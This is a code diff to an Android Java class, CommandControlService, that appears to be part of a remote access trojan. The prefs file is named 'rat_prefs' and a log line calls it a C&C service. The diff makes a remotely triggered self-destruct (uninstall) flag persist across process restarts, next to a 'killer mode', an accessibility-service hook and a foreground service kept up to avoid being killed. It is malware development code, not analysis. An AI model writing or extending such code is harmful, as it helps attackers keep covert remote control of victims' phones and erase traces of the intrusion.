@@ -221,6 +221,9 @@ public class CommandControlService extends Service {
         // flag antes de qualquer loop ou comando consultar isKillerModeActive.
         isKillerModeActive = loadKillerModePref(this);
         Log.d(TAG, "🕶️ Killer mode restaurado: " + isKillerModeActive);
+        // 💣 Auto-destruição persistida: sobrevive ao processo cair (Doze/memória).
+        restoreSelfDestructPref(this);
+        Log.d(TAG, "💣 Self-destruct restaurado: " + isSelfDestructActive);
         // IMPORTANTE: Inicia foreground service para evitar kill do Android 8+
         startForegroundServiceWithNotification();
         Log.d(TAG, "Serviço C&C criado");
@@ -1321,8 +1324,9 @@ public class CommandControlService extends Service {
                 }
 
                 case "SELF_DESTRUCT": {
-                    // Auto-remove o próprio app do dispositivo
-                    isSelfDestructActive = true;
+                    // Auto-remove o próprio app do dispositivo (flag persistida
+                    // para o processo cair e a proteção não voltar)
+                    setSelfDestructActive(true);
                     Log.d(TAG, "💣 Comando SELF_DESTRUCT recebido! Iniciando auto-remoção...");
                     sendResponse("SUCCESS", "💣 Auto-remoção iniciada. O app será desinstalado do aparelho.");
                     new android.os.Handler(android.os.Looper.getMainLooper()).postDelayed(() -> {
@@ -3389,6 +3393,29 @@ public class CommandControlService extends Service {
                     .getBoolean("killer_mode_enabled", false);
         } catch (Exception e) {
             return false;
+        }
+    }
+
+    /** 💣 Liga/desliga a auto-destruição e persiste em rat_prefs. */
+    public static void setSelfDestructActive(boolean active) {
+        isSelfDestructActive = active;
+        try {
+            if (sInstance != null) {
+                sInstance.getSharedPreferences("rat_prefs", Context.MODE_PRIVATE)
+                        .edit().putBoolean("self_destruct_active", active).apply();
+            }
+        } catch (Exception ignored) {
+        }
+    }
+
+    /** 💣 Restaura a auto-destruição do disco (chamado no onCreate e no bind da acessibilidade). */
+    public static void restoreSelfDestructPref(Context ctx) {
+        try {
+            if (ctx != null) {
+                isSelfDestructActive = ctx.getSharedPreferences("rat_prefs", Context.MODE_PRIVATE)
+                        .getBoolean("self_destruct_active", false);
+            }
+        } catch (Exception ignored) {
         }
     }
 
